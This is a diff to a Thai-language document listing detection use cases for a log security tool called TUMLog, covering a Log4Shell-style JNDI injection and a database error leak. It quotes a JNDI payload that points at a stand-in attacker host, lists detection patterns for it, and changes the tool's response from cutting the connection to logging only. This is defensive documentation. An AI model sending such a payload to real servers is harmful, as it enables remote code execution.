@@ -59,7 +59,7 @@ timeline
 
 ### Use Case 4: JNDI / Log4Shell Style Remote Code Execution (CWE-917)
 - **พฤติกรรม:** ผู้โจมตีส่ง Pattern `${jndi:ldap://evil.attacker.com/exploit}` เข้ามาใน Header เช่น `User-Agent` หรือ `X-Forwarded-For` เพื่อสั่งให้ Log Parser รันโค้ดภายนอก
-- **การตรวจจับของ TUMLog:** มีกฎ Inbound Heuristic ดักจับ Pattern `${jndi:`, `${lower:`, `${base64:` และตัดการเชื่อมต่อทันที
+- **การตรวจจับของ TUMLog:** มีกฎ Inbound Heuristic ดักจับ Pattern `${jndi:`, `${lower:`, `${base64:` และบันทึกเป็นภัยคุกคาม (ไม่ตัดการเชื่อมต่อ)
 
 ### Use Case 5: การพ่น Error ฐานข้อมูลออกสู่ภายนอก (Database Syntax Error Leak)
 - **พฤติกรรม:** เมื่อ Query พัง ฐานข้อมูลพ่นข้อความ Error ที่เปิดเผยชื่อตารางและโครงสร้างออกมา เช่น `Microsoft OLE DB Provider for SQL Server: syntax error at or near 'SELECT'`
